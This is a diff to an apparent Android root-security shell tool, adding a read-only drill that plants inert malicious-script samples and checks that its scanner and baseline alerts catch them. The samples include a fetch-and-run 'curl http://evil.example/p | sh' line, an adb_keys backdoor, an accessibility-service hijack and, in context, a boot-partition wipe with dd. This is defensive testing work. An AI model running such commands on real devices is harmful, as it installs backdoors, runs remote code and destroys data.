@@ -949,6 +949,44 @@ test_protect() {
   say "== $ok đòn bị chặn, $bad đòn lọt ($n app đang chạy) =="
 }
 
+# Diễn tập cảnh báo sớm (v2.9): CHỈ ĐỌC - không bật quyền nào, không đổi mốc thật.
+# Phần 1 quét mẫu độc trong thư mục tạm; phần 2 giả "mốc cũ" thiếu một mục để xem cảnh báo có bật lên không.
+test_canhbao() {
+  T="$RG_DATA/testkit_cb"; rm -rf "$T"; mkdir -p "$T"; ok=0; tot=0
+  ket_cb() { tot=$((tot+1)); if [ "$2" = 1 ]; then ok=$((ok+1)); echo "[BẮT ĐƯỢC] $1"; else echo "[LỌT] $1"; fi; }
+  echo "### PHẦN 1 - Quét mẫu (vô hại, dòng đầu là exit 0) ###"
+  printf '#!/system/bin/sh\nexit 0\nsettings put secure enabled_accessibility_services com.evil/.S\n' > "$T/trojan_a11y.sh"
+  printf '#!/system/bin/sh\nexit 0\ncat /sdcard/k.pub >> /data/misc/adb/adb_keys\n' > "$T/adb_backdoor.sh"
+  printf '#!/system/bin/sh\nexit 0\ncurl -s http://evil.example/p | sh\n' > "$T/downloader.sh"
+  mkdir -p "$T/zmod/zygisk" "$T/zmod/webroot" "$T/zmod/system/etc/security/cacerts"
+  printf 'id=rg_test_cb\nname=Mau canh bao\n' > "$T/zmod/module.prop"; printf '\177ELF' > "$T/zmod/zygisk/arm64-v8a.so"
+  echo '<script>ksu.exec("id")</script>' > "$T/zmod/webroot/index.html"; echo x > "$T/zmod/system/etc/security/cacerts/abcd1234.0"
+  for cbf in trojan_a11y adb_backdoor downloader; do
+    cmd_scan "$T/$cbf.sh" > "$T/o" 2>&1; o=$(cat "$T/o"); [ "$SCAN_MAX" = 3 ] && h=1 || h=0; ket_cb "script $cbf.sh -> $(echo "$o" | sed -n 's/^Kết luận: //p')" $h
+  done
+  o=$(cmd_scan "$T/zmod" 2>&1)
+  echo "$o" | grep -q Zygisk && h=1 || h=0; ket_cb "module có Zygisk" $h
+  echo "$o" | grep -q 'WebUI' && h=1 || h=0; ket_cb "module có WebUI gọi lệnh root" $h
+  echo "$o" | grep -q 'chứng chỉ CA' && h=1 || h=0; ket_cb "module thêm chứng chỉ CA" $h
+  echo; echo "### PHẦN 2 - Giả mốc cũ thiếu một mục (không đổi mốc thật) ###"
+  HIGH=0; WARN=0; r=""; add() { r="$r
+$1"; }
+  RG_REAL=$RG_DATA; mkdir -p "$T/data/baseline"
+  for k in a11y notif overlay adbkeys ca zygisk sig; do
+    case $k in a11y) cur=$(snap_a11y);; notif) cur=$(snap_notif);; overlay) cur=$(snap_overlay);; adbkeys) cur=$(snap_adbkeys);;
+      ca) cur=$(snap_ca);; zygisk) cur=$(snap_zygisk);; sig) cur=$(snap_sig);; esac
+    n=$(printf '%s\n' "$cur" | grep -c .)
+    if [ "$n" = 0 ]; then echo "[BỎ QUA] $k: máy đang không có mục nào để giả mất"; continue; fi
+    printf '%s\n' "$cur" | grep . | sed '1d' > "$T/data/baseline/$k"
+    r=""; RG_DATA="$T/data"; watch_list "$k" "$k" "$cur" W; RG_DATA=$RG_REAL
+    echo "$r" | grep -q 'MỚI so với mốc' && h=1 || h=0; ket_cb "$k: thêm 1 mục mới ($(printf '%s\n' "$cur" | grep . | head -n1 | cut -c1-50))" $h
+  done
+  usb=$(settings get global adb_enabled 2>/dev/null)
+  echo "[THÔNG TIN] Gỡ lỗi USB hiện: $([ "$usb" = 1 ] && echo "BẬT -> rguard check sẽ cảnh báo" || echo "tắt")"
+  rm -rf "$T"
+  echo "== Cảnh báo sớm: bắt được $ok/$tot =="
+}
+
 cmd_test() {
   export RG_NO_SPLASH=1   # bài thử giả lập tấn công: không vẽ kết quả giả lên logo khởi động
   case "$1" in
@@ -958,6 +996,7 @@ cmd_test() {
     su) test_su; return;;
     sugate) test_sugate; return;;
     protect) test_protect; return;;
+    canhbao) test_canhbao; return;;
   esac
   T="$RG_DATA/testkit"; rm -rf "$T"; mkdir -p "$T"
   mk_sample "$T/wiper" rg_test_wiper "Mau: pha may" customize.sh 'dd if=/dev/zero of=/dev/block/by-name/boot
@@ -1089,6 +1128,7 @@ Kiểm tra hằng ngày
 Cài module
   rguard scan <file.zip>    Quét module TRƯỚC khi cài
   rguard scan <file.sh>     Quét một script trước khi chạy
+  rguard test canhbao       Diễn tập cảnh báo sớm (chỉ đọc, không bật quyền nào)
   rguard approve <id|all>   Duyệt module bị giữ lại
   rguard strict on|off      Giữ lại MỌI bản cập nhật module chờ duyệt
   rguard baseline           Ghi mốc mới (sau khi cập nhật APatch/boot hợp lệ)
